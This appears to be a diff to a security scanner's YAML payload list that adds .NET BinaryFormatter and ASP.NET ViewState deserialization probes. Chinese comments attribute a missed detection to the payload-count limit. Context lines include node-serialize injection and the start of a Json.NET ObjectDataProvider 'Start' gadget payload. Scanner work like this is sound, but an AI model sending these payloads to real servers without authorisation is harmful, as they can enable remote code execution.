@@ -72,6 +72,16 @@ deserialization:
     description: Node node-serialize 函数注入
   - payload: '{"type":"Buffer","data":[100,101,115,101,114,95,116,101,115,116]}'
     description: Node Buffer 反序列化探针
+  # 2026-10-30（8791 R5 归因）：/api/dotnet FN 根因——deserialization 池缺 dotnet 子类，
+  # java 8 条把 max_payloads=8 窗口占满 ⇒ dotnet payload 永远发不出（bundle 0 请求 1 秒结束）。
+  # 靶点判据 = AAEAAAD BinaryFormatter 魔数 → 500 System.Runtime.Serialization: TypeLoadException。
+  dotnet:
+  - payload: AAEAAAD/////AQAAAAAAAAAEAQAAAClTeXN0ZW0uV2luZG93cy5EYXRhLk9iamVjdERhdGFQcm92aWRlcgEAAAA=
+    description: .NET BinaryFormatter ObjectDataProvider 探测
+  - payload: AAEAAAD/////AQAAAAAAAAAMAgAAAldTeXN0ZW0uQ29sbGVjdGlvbnMuR2VuZXJpYwEAAAA=
+    description: .NET BinaryFormatter 短魔数探测
+  - payload: /wEy0gAAAHBTTUVYAQAAAEQAAABTWVNURU0uV0VCLlVJLkxPU0
+    description: ASP.NET ViewState 反序列化探测
 dotnet_deserialization:
   json_net:
   - payload: '{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start","MethodParameters":{"$type":"System.Collections.ArrayList,
